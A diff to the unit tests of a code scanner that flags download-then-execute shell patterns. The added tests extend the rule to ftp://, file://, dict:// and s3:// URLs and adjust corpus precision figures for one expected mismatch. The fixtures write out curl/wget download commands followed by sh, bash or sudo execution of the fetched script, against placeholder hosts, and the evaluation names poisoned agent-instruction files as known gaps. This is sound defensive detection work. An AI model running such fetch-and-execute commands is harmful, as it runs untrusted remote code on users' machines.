@@ -1132,6 +1132,78 @@ class Suite(unittest.TestCase):
                          ["code.split_download_and_execute_remote_name_candidate"])
         self.assertEqual(findings[0]["matches"], 1)
 
+    def test_split_download_and_execute_remote_name_non_http_detected(self):
+        # G56: the remote-name form now covers any URL scheme of two
+        # or more characters (G35's scheme class, applied to the G29
+        # matcher) — curl supports schemes beyond HTTP(S), so a
+        # remote-name download over ftp://, file://, dict:// or a
+        # custom scheme such as s3:// followed by execution of the
+        # saved file fires the same rule. Schemes are case-insensitive
+        # per RFC 3986, so an uppercase FTP:// fires too.
+        for raw in (
+            b"curl -O ftp://example.invalid/setup.sh\nsh setup.sh\n",
+            b"curl --remote-name ftp://example.invalid/install.sh\nbash install.sh\n",
+            b"curl -O file:///tmp/setup.sh\nsh setup.sh\n",
+            b"curl --remote-name file:///tmp/install.sh\nbash install.sh\n",
+            b"wget dict://example.invalid/run.sh\nsh run.sh\n",
+            b"curl -O s3://example.invalid/tool.sh\nsh tool.sh\n",
+            b"curl -O FTP://example.invalid/setup.sh\nsh setup.sh\n",
+            b"curl -O \"ftp://example.invalid/setup.sh\"\nsh setup.sh\n",
+            b"curl -O ftp://example.invalid/setup.sh?x=1\nsh setup.sh\n",
+            b"wget ftp://example.invalid/setup.sh\nchmod +x setup.sh && ./setup.sh\n",
+            b"curl -O ftp://example.invalid/setup.sh && bash setup.sh\n",
+            b"curl -O ftp://example.invalid/setup.sh\nsudo /bin/bash setup.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.split_download_and_execute_remote_name_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_split_download_and_execute_remote_name_non_http_negatives(self):
+        # The same narrownesses as the http(s) form, over a non-http(s)
+        # URL: a one-character "scheme" (a drive-letter-like C://) is
+        # not a URL scheme, a host-only or trailing-slash URL has no
+        # usable local name, a URL-encoded segment is not covered, and
+        # a download followed by inspection or extraction is not an
+        # execution.
+        for raw in (
+            b"curl -O C://setup.sh\nsh setup.sh\n",
+            b"curl -O ftp://example.invalid/\nsh setup.sh\n",
+            b"curl -O ftp://example.invalid\nsh setup.sh\n",
+            b"curl -O ftp://example.invalid/setup%20x.sh\nsh setup.sh\n",
+            b"curl -O file:///tmp/setup%20x.sh\nsh setup.sh\n",
+            b"curl -O ftp://example.invalid/setup.sh\n",
+            b"curl -O ftp://example.invalid/setup.sh\ncat setup.sh\n",
+            b"wget ftp://example.invalid/tool.tar.gz\ntar -xzf tool.tar.gz\n",
+            b"curl -O ftp://example.invalid/a.sh\nsh b.sh\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertNotIn("code.split_download_and_execute_remote_name_candidate",
+                             [f["rule_id"] for f in findings])
+
+    def test_split_download_and_execute_remote_name_non_http_in_shell_script(self):
+        (self.project / "setup.sh").write_text(
+            "#!/bin/sh\ncurl -O ftp://example.invalid/setup.sh\nsh setup.sh\n")
+        report = self.scan(["setup.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.split_download_and_execute_remote_name_candidate")
+
+    def test_split_download_and_execute_remote_name_non_http_many_downloads_stay_fast(self):
+        # The widened scheme class must not reintroduce the quadratic
+        # trap the two-pass matcher avoids: a download-heavy file of
+        # non-http(s) remote-name downloads still scans quickly.
+        raw = b"curl -O ftp://example.invalid/x.sh\n" * 2000
+        start = time.monotonic()
+        findings = bg.inspect_source(raw)["findings"]
+        self.assertLess(time.monotonic() - start, 2.0)
+        self.assertEqual(findings, [])
+        findings = bg.inspect_source(raw + b"sh x.sh\n")["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["code.split_download_and_execute_remote_name_candidate"])
+        self.assertEqual(findings[0]["matches"], 1)
+
     def test_archive_extract_and_execute_detected(self):
         # G41: an archive extraction (tar -x, unzip) in the same file as
         # a later execution of a script from the extracted tree — a
@@ -1281,6 +1353,32 @@ class Suite(unittest.TestCase):
                  for item in result["correlations"]], expected)
             for item in result["correlations"]:
                 self.assertEqual(item["classification"], "candidate_requires_review")
+
+    def test_cross_file_download_and_execute_non_http_remote_name(self):
+        # G56: the correlation shares the G29 matcher regex, so the
+        # widening flows into it — a remote-name download over a
+        # non-http(s) URL in one file and execution of the saved file
+        # in another now correlates, in either manifest order. A
+        # one-character "scheme" has no usable local name and still
+        # does not correlate.
+        for files, expected in (
+            ([b"curl -O ftp://example.invalid/setup.sh\n",
+              b"sh setup.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"wget file:///tmp/run.sh\n",
+              b"bash run.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"sh setup.sh\n",
+              b"curl -O s3://example.invalid/setup.sh\n"],
+             [{"download_file_index": 1, "execution_file_index": 0, "pairs": 1}]),
+            ([b"curl -O C://setup.sh\n",
+              b"sh setup.sh\n"],
+             []),
+        ):
+            result = bg.correlate_cross_file_download_execute(files)
+            self.assertEqual(
+                [{key: item[key] for key in ("download_file_index", "execution_file_index", "pairs")}
+                 for item in result["correlations"]], expected)
 
     def test_cross_file_download_and_execute_negatives(self):
         # A download alone, an execution alone, downloading one file
@@ -3793,11 +3891,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "12")
         self.assertEqual(result["entries_evaluated"], 132)
-        # v12's labels are current: the fifteen new entries measure the
-        # G37 cross-file correlation, and no frozen fixture carries a
-        # multi-file entry, so there are no mismatches — the frozen v11
-        # manifest is untouched.
-        self.assertEqual(result["mismatches"], [])
+        # v12's labels predate G56: the fifteen new entries measure the
+        # G37 cross-file correlation, and the frozen v12 manifest is
+        # untouched — but its n64 entry documents the G29 http(s)-only
+        # scope limit that G56 closes, so it is the single expected
+        # mismatch (a correlation false positive, not a rule error);
+        # corpus v18 (G57) re-measures n64 with a revised label.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
         self.assertEqual(result["overall"]["true_positives"], 69)
         self.assertEqual(result["overall"]["false_positives"], 0)
         self.assertEqual(result["overall"]["false_negatives"], 0)
@@ -3820,14 +3923,15 @@ class Corpus(unittest.TestCase):
                 self.assertEqual(metrics["recall"], 1.0)
         header = result["per_rule"]["code.credential_in_header_or_url_candidate"]
         self.assertEqual(header["true_positives"], 18)
-        # The correlation is measured separately: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         self.assertEqual([gap["id"] for gap in result["known_gaps"]],
                          ["x01-poisoned-agents-md", "x02-poisoned-issue", "x03-poisoned-setup"])
@@ -3928,11 +4032,15 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "13")
         self.assertEqual(result["entries_evaluated"], 142)
-        # v13's labels are current: the ten new entries measure the G41
-        # archive-extract-and-execute rule, and no frozen fixture carries
-        # a tar/unzip command, so there are no mismatches — the frozen
-        # v12 manifest is untouched.
-        self.assertEqual(result["mismatches"], [])
+        # v13's labels are current for the ten new G41 entries, and no
+        # frozen fixture carries a tar/unzip command — but the frozen
+        # v12 entries it inherits include n64, which documents the G29
+        # http(s)-only scope limit that G56 closes, so it is the single
+        # expected mismatch; the frozen v12 manifest is untouched.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
         self.assertEqual(result["overall"]["true_positives"], 74)
         self.assertEqual(result["overall"]["false_positives"], 0)
         self.assertEqual(result["overall"]["false_negatives"], 0)
@@ -3946,14 +4054,15 @@ class Corpus(unittest.TestCase):
                 self.assertEqual(metrics["recall"], 1.0)
         archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
         self.assertEqual(archive["true_positives"], 5)
-        # The correlation is unchanged from v12: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         self.assertEqual([gap["id"] for gap in result["known_gaps"]],
                          ["x01-poisoned-agents-md", "x02-poisoned-issue", "x03-poisoned-setup"])
@@ -4049,11 +4158,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "14")
         self.assertEqual(result["entries_evaluated"], 157)
-        # v14's labels are current: the fifteen new entries measure the
-        # G43 cross-file archive-extraction correlation, and no frozen
-        # fixture carries a multi-file archive entry, so there are no
-        # mismatches — the frozen v13 manifest is untouched.
-        self.assertEqual(result["mismatches"], [])
+        # v14's labels are current for the fifteen new G43 entries, and
+        # no frozen fixture carries a multi-file archive entry — but the
+        # frozen v12 entries it inherits include n64, which documents
+        # the G29 http(s)-only scope limit that G56 closes, so it is
+        # the single expected mismatch; the frozen v13 manifest is
+        # untouched.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
         self.assertEqual(result["overall"]["true_positives"], 74)
         self.assertEqual(result["overall"]["false_positives"], 0)
         self.assertEqual(result["overall"]["false_negatives"], 0)
@@ -4067,14 +4181,15 @@ class Corpus(unittest.TestCase):
                 self.assertEqual(metrics["recall"], 1.0)
         archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
         self.assertEqual(archive["true_positives"], 5)
-        # The G37 correlation is unchanged from v13: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         # The G43 correlation is measured for the first time: seven
         # positives correlate, eight negatives do not, precision/recall 1.0.
@@ -4215,12 +4330,16 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "15")
         self.assertEqual(result["entries_evaluated"], 160)
-        # v15's labels are current: the three new entries measure the
-        # G47 extract/local-tool shapes as no_correlation archive
-        # entries, and no frozen fixture carries a multi-file archive
-        # entry, so there are no mismatches — the frozen v14 manifest
-        # is untouched.
-        self.assertEqual(result["mismatches"], [])
+        # v15's labels are current for the three new G47 entries, and no
+        # frozen fixture carries a multi-file archive entry — but the
+        # frozen v12 entries it inherits include n64, which documents
+        # the G29 http(s)-only scope limit that G56 closes, so it is
+        # the single expected mismatch; the frozen v14 manifest is
+        # untouched.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
         self.assertEqual(result["overall"]["true_positives"], 74)
         self.assertEqual(result["overall"]["false_positives"], 0)
         self.assertEqual(result["overall"]["false_negatives"], 0)
@@ -4234,14 +4353,15 @@ class Corpus(unittest.TestCase):
                 self.assertEqual(metrics["recall"], 1.0)
         archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
         self.assertEqual(archive["true_positives"], 5)
-        # The G37 correlation is unchanged from v14: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         # The G43 correlation gains three true negatives: seven
         # positives correlate, eleven negatives do not, precision/recall
@@ -4440,13 +4560,17 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["schema"], "bastionglass.corpus-evaluation.v1")
         self.assertEqual(result["corpus_version"], "16")
         self.assertEqual(result["entries_evaluated"], 172)
-        # v16's labels are current: the twelve new entries measure the
-        # G48 URL-narrowing on labeled data (six positives for the
-        # retained detection positions, six negatives for the silent
-        # side incl. the pinned webhook-path recall cost), and no frozen
-        # fixture carries a new mismatch — the frozen v15 manifest is
-        # untouched.
-        self.assertEqual(result["mismatches"], [])
+        # v16's labels are current for the twelve new G48 entries (six
+        # positives for the retained detection positions, six negatives
+        # for the silent side incl. the pinned webhook-path recall
+        # cost) — but the frozen v12 entries it inherits include n64,
+        # which documents the G29 http(s)-only scope limit that G56
+        # closes, so it is the single expected mismatch; the frozen v15
+        # manifest is untouched.
+        self.assertEqual(len(result["mismatches"]), 1)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
         self.assertEqual(result["overall"]["true_positives"], 80)
         self.assertEqual(result["overall"]["false_positives"], 0)
         self.assertEqual(result["overall"]["false_negatives"], 0)
@@ -4463,14 +4587,15 @@ class Corpus(unittest.TestCase):
         self.assertEqual(header_or_url["true_positives"], 24)
         archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
         self.assertEqual(archive["true_positives"], 5)
-        # The G37 correlation is unchanged from v15: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         # The G43 correlation is unchanged from v15: seven positives
         # correlate, eleven negatives do not, precision/recall 1.0.
@@ -4607,8 +4732,15 @@ class Corpus(unittest.TestCase):
         # final-segment ids labeled negative that fire the header-or-URL
         # rule, with the mismatch recorded rather than silently relabeled.
         # The frozen v16 manifest is untouched.
-        self.assertEqual(len(result["mismatches"]), 10)
-        for mismatch, entry_id in zip(result["mismatches"], (
+        # The eleventh mismatch is n64 (first in manifest order): the
+        # frozen v12 entry documents the G29 http(s)-only scope limit
+        # that G56 closes, so it now correlates — an expected mismatch,
+        # not a rule error.
+        self.assertEqual(len(result["mismatches"]), 11)
+        self.assertEqual(result["mismatches"][0]["id"], "n64-split-ftp-remote-name")
+        self.assertEqual(result["mismatches"][0]["expected"], "no_correlation")
+        self.assertEqual(result["mismatches"][0]["actual"], "correlation")
+        for mismatch, entry_id in zip(result["mismatches"][1:], (
                 "n87-curl-url-final-segment-id-v1-sk",
                 "n88-curl-url-final-segment-id-users-ghp",
                 "n89-curl-url-final-segment-id-v2-query-xoxb",
@@ -4643,14 +4775,15 @@ class Corpus(unittest.TestCase):
         self.assertEqual(header_or_url["false_positives"], 10)
         archive = result["per_rule"]["code.archive_extract_and_execute_candidate"]
         self.assertEqual(archive["true_positives"], 5)
-        # The G37 correlation is unchanged from v16: seven positives
-        # correlate, eight negatives do not, precision/recall 1.0.
+        # The G37 correlation carries the n64 mismatch G56 closes:
+        # seven positives correlate, seven negatives do not, one
+        # false positive (n64), precision 7/8, recall 1.0.
         correlation = result["correlation"]
         self.assertEqual(correlation["true_positives"], 7)
-        self.assertEqual(correlation["false_positives"], 0)
+        self.assertEqual(correlation["false_positives"], 1)
         self.assertEqual(correlation["false_negatives"], 0)
-        self.assertEqual(correlation["true_negatives"], 8)
-        self.assertEqual(correlation["precision"], 1.0)
+        self.assertEqual(correlation["true_negatives"], 7)
+        self.assertEqual(correlation["precision"], 7 / 8)
         self.assertEqual(correlation["recall"], 1.0)
         # The G43 correlation is unchanged from v16: seven positives
         # correlate, eleven negatives do not, precision/recall 1.0.
